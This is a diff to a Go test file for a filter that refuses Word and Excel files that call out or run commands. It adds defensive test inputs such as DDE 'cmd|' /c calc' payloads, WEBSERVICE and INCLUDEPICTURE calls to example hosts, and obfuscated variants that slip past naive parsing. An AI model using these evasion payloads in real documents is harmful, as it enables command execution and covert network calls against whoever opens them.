@@ -129,10 +129,18 @@ func TestAnOfficeDocumentIsParsedNotSearched(t *testing.T) {
 		"deleted instruction": {doc(begin + `<w:r><w:delInstrText>` + inc + `</w:delInstrText></w:r>` + end), false},
 		"fields too deep":     {doc(strings.Repeat(begin, officeMaxFields+1)), false},
 		// A field inside another makes part of its instruction, here its first word.
-		"word from a field inside": {doc(begin + begin + instr(`QUOTE "INCLUDE"`) + end + instr(`PICTURE "https://e.example/t.png"`) + end), false},
-		"field after the word":     {doc(begin + instr(`IF `) + begin + instr(`MERGEFIELD a`) + end + instr(` = 1 "x" "y"`) + end), true},
-		"soft hyphen":              {doc(begin + instr("INC\u00adLUDEPICTURE \"https://e.example/t.png\"") + end), false},
-		"fullwidth":                {doc(begin + instr("ＩＮＣＬＵＤＥＰＩＣＴＵＲＥ \"https://e.example/t.png\"") + end), false},
+		"word from a field inside":    {doc(begin + begin + instr(`QUOTE "INCLUDE"`) + end + instr(`PICTURE "https://e.example/t.png"`) + end), false},
+		"simple field makes the word": {doc(begin + `<w:fldSimple w:instr=" QUOTE INCLUDE "/>` + instr(`PICTURE "https://e.example/t.png"`) + end), false},
+		"another document":            {doc(begin + instr(` RD "https://e.example/a.docx" `) + end), false},
+		// Ordinary fields inside fields: a footer's page count less one, an IF on a
+		// page number, a table of contents whose result holds page references.
+		"pages less one": {doc(begin + instr(" = ") + begin + instr(" NUMPAGES ") + end + instr(" - 1 ") + end), true},
+		"if on a page":   {doc(begin + instr("IF") + begin + instr("PAGE") + end + instr(` = 1 "a" "b"`) + end), true},
+		"contents": {doc(begin + instr(` TOC \o "1-3" \h `) + `<w:r><w:fldChar w:fldCharType="separate"/></w:r>` +
+			begin + instr(` PAGEREF _Toc1 \h `) + end + end), true},
+		"field after the word": {doc(begin + instr(`IF `) + begin + instr(`MERGEFIELD a`) + end + instr(` = 1 "x" "y"`) + end), true},
+		"soft hyphen":          {doc(begin + instr("INC\u00adLUDEPICTURE \"https://e.example/t.png\"") + end), false},
+		"fullwidth":            {doc(begin + instr("ＩＮＣＬＵＤＥＰＩＣＴＵＲＥ \"https://e.example/t.png\"") + end), false},
 		// An equation's fraction (m:f) is no formula, transitional or strict.
 		"fraction": {doc(`<m:oMath xmlns:m="http://schemas.openxmlformats.org/officeDocument/2006/math"><m:f><m:num><m:r><m:t>1</m:t></m:r></m:num></m:f></m:oMath>`), true},
 		"strict fraction": {map[string]string{"word/document.xml": `<w:document xmlns:w="` + strictWordML + `"><w:body><w:p>` +
@@ -172,28 +180,38 @@ func TestAWorkbookThatReachesOutIsNotKept(t *testing.T) {
 		extra map[string]string
 		kept  bool
 	}{
-		"sum":                {sheet("SUM(A1:A3)"), true},
-		"dde":                {sheet(`cmd|' /c calc'!A0`), false},
-		"web service":        {sheet(`WEBSERVICE("http://x.example")`), false},
-		"external":           {map[string]string{"xl/externalLinks/externalLink1.xml": "<externalLink/>"}, false},
-		"connection":         {map[string]string{"xl/connections.xml": "<connections/>"}, false},
-		"macro sheet":        {map[string]string{"xl/macrosheets/sheet1.xml": "<a/>"}, false},
-		"split by a comment": {sheet(`WEBSER<!--x-->VICE("http://x.example/"&amp;A1)`), false},
-		"split by cdata":     {sheet(`cmd<![CDATA[|]]>' /c calc'!A0`), false},
-		"image":              {sheet(`IMAGE("http://x.example/a.png")`), false},
-		"sheet elsewhere":    {map[string]string{"data/s1.xml": `<worksheet><sheetData><row><c><f>WEBSERVICE("http://x")</f></c></row></sheetData></worksheet>`}, false},
-		"defined name":       {map[string]string{"xl/workbook.xml": `<workbook><definedNames><definedName name="x">WEBSERVICE("http://x")</definedName></definedNames></workbook>`}, false},
-		"conditional format": {map[string]string{"xl/worksheets/sheet1.xml": `<worksheet><conditionalFormatting><cfRule><formula>WEBSERVICE("http://x")</formula></cfRule></conditionalFormatting></worksheet>`}, false},
-		"validation":         {map[string]string{"xl/worksheets/sheet1.xml": `<worksheet><dataValidations><dataValidation><formula1>WEBSERVICE("http://x")</formula1></dataValidation></dataValidations></worksheet>`}, false},
-		"web add-in":         {map[string]string{"xl/_rels/workbook.xml.rels": `<Relationships><Relationship Id="r1" Type="http://schemas.microsoft.com/office/2011/relationships/webextension" Target="webextensions/webextension1.xml"/></Relationships>`}, false},
-		"two main parts":     {map[string]string{"word/document.xml": "<a/>"}, false},
-		"rtd with a space":   {sheet(`RTD ("p",,"x")`), false},
-		"stock history":      {sheet(`_xlfn.STOCKHISTORY("MSFT",TODAY())`), false},
-		"table column":       {map[string]string{"xl/tables/table1.xml": `<table><tableColumns><tableColumn id="1" name="a"><calculatedColumnFormula>WEBSERVICE("http://x.example")</calculatedColumnFormula></tableColumn></tableColumns></table>`}, false},
-		"pivot field":        {map[string]string{"xl/pivotCache/pivotCacheDefinition1.xml": `<pivotCacheDefinition><cacheFields><cacheField name="f" formula="WEBSERVICE(&quot;http://x&quot;)"/></cacheFields></pivotCacheDefinition>`}, false},
-		"list from a sheet":  {x14List(`Lists!$A$1:$A$5`), true},
-		"list from the web":  {x14List(`WEBSERVICE("http://x.example")`), false},
-		"list with a decoy":  {x14List(`Lists!$A$1</xm:f><xm:f>WEBSERVICE("http://x.example")`), false},
+		"sum":                  {sheet("SUM(A1:A3)"), true},
+		"dde":                  {sheet(`cmd|' /c calc'!A0`), false},
+		"web service":          {sheet(`WEBSERVICE("http://x.example")`), false},
+		"external":             {map[string]string{"xl/externalLinks/externalLink1.xml": "<externalLink/>"}, false},
+		"connection":           {map[string]string{"xl/connections.xml": "<connections/>"}, false},
+		"macro sheet":          {map[string]string{"xl/macrosheets/sheet1.xml": "<a/>"}, false},
+		"split by a comment":   {sheet(`WEBSER<!--x-->VICE("http://x.example/"&amp;A1)`), false},
+		"split by cdata":       {sheet(`cmd<![CDATA[|]]>' /c calc'!A0`), false},
+		"image":                {sheet(`IMAGE("http://x.example/a.png")`), false},
+		"sheet elsewhere":      {map[string]string{"data/s1.xml": `<worksheet><sheetData><row><c><f>WEBSERVICE("http://x")</f></c></row></sheetData></worksheet>`}, false},
+		"defined name":         {map[string]string{"xl/workbook.xml": `<workbook><definedNames><definedName name="x">WEBSERVICE("http://x")</definedName></definedNames></workbook>`}, false},
+		"conditional format":   {map[string]string{"xl/worksheets/sheet1.xml": `<worksheet><conditionalFormatting><cfRule><formula>WEBSERVICE("http://x")</formula></cfRule></conditionalFormatting></worksheet>`}, false},
+		"validation":           {map[string]string{"xl/worksheets/sheet1.xml": `<worksheet><dataValidations><dataValidation><formula1>WEBSERVICE("http://x")</formula1></dataValidation></dataValidations></worksheet>`}, false},
+		"web add-in":           {map[string]string{"xl/_rels/workbook.xml.rels": `<Relationships><Relationship Id="r1" Type="http://schemas.microsoft.com/office/2011/relationships/webextension" Target="webextensions/webextension1.xml"/></Relationships>`}, false},
+		"two main parts":       {map[string]string{"word/document.xml": "<a/>"}, false},
+		"rtd with a space":     {sheet(`RTD ("p",,"x")`), false},
+		"stock history":        {sheet(`_xlfn.STOCKHISTORY("MSFT",TODAY())`), false},
+		"table column":         {map[string]string{"xl/tables/table1.xml": `<table><tableColumns><tableColumn id="1" name="a"><calculatedColumnFormula>WEBSERVICE("http://x.example")</calculatedColumnFormula></tableColumn></tableColumns></table>`}, false},
+		"pivot field":          {map[string]string{"xl/pivotCache/pivotCacheDefinition1.xml": `<pivotCacheDefinition><cacheFields><cacheField name="f" formula="WEBSERVICE(&quot;http://x&quot;)"/></cacheFields></pivotCacheDefinition>`}, false},
+		"list from a sheet":    {x14List(`Lists!$A$1:$A$5`), true},
+		"list from the web":    {x14List(`WEBSERVICE("http://x.example")`), false},
+		"list with a decoy":    {x14List(`Lists!$A$1</xm:f><xm:f>WEBSERVICE("http://x.example")`), false},
+		"escaped name":         {sheet(`WEB_x0053_ERVICE("http://x.example")`), false},
+		"escaped bar":          {sheet(`cmd_x007C_' /c calc'!A0`), false},
+		"image passed by name": {sheet(`_xlfn.MAP(A1:A2,_xlfn.IMAGE)`), false},
+		"other workbook":       {sheet(`'https://e.example/[Book1.xlsx]Sheet1'!A1`), false},
+		"threshold": {map[string]string{"xl/worksheets/sheet1.xml": `<worksheet><conditionalFormatting sqref="A1"><cfRule type="colorScale" priority="1"><colorScale>` +
+			`<cfvo type="formula" val="LEN(WEBSERVICE(&quot;http://e.example/&quot;))"/><cfvo type="max"/></colorScale></cfRule></conditionalFormatting></worksheet>`}, false},
+		// Words in a string, and a name of the workbook's own, call nothing.
+		"a call in words":    {sheet(`"Call (212) 555-0100"`), true},
+		"a bar in words":     {sheet(`"a|b"`), true},
+		"a name like a call": {sheet(`Recall(A1)`), true},
 		// An element inside a formula, which would end or restart what omni reads of it.
 		"element inside": {sheet(`WEBSERVICE("http://x.example")<x:f xmlns:x="urn:decoy"/>`), false},
 		"formula inside": {sheet(`WEBSERVICE("http://x.example")<formula></formula>`), false},
@@ -223,5 +241,23 @@ func TestAnOfficePartTooLargeToReadIsRefused(t *testing.T) {
 	}
 	if ext, why := officeKind(b.Bytes()); ext != "" || why == "" {
 		t.Errorf("kept as %q", ext)
+	}
+}
+
+// A part whose fields would cost too much to follow every way Word may read them is
+// refused as too large, quickly, whatever its shape: here a field whose first word
+// never settles, inside many others, beside an element Word may skip over and over.
+func TestAPartTooCostlyToFollowIsRefused(t *testing.T) {
+	t.Parallel()
+	begin := `<w:r><w:fldChar w:fldCharType="begin"/></w:r>`
+	instr := func(s string) string { return `<w:r><w:instrText>` + s + `</w:instrText></w:r>` }
+	long := strings.Repeat("A", 64)
+	body := strings.Repeat(begin+instr(long+" "), officeMaxFields-3) + begin + instr("P") +
+		`<x:a>` + instr("B") + `</x:a><x:a>` + instr("C") + `</x:a>` + instr(" ") + begin + `<x:a>` + instr("X") + `</x:a>`
+	unit := `<x:a><w:instrText> </w:instrText></x:a>`
+	body += strings.Repeat(unit, (4<<20)/len(unit))
+	part := `<w:document xmlns:w="` + wordML + `" xmlns:mc="` + markupCompat + `" xmlns:x="urn:decoy" mc:Ignorable="x"><w:body><w:p>` + body + `</w:p></w:body></w:document>`
+	if _, why := officeKind(docx(t, map[string]string{"word/document.xml": part})); why != whyLarge {
+		t.Fatalf("a part with fields too costly to follow: %q, want %q", why, whyLarge)
 	}
 }
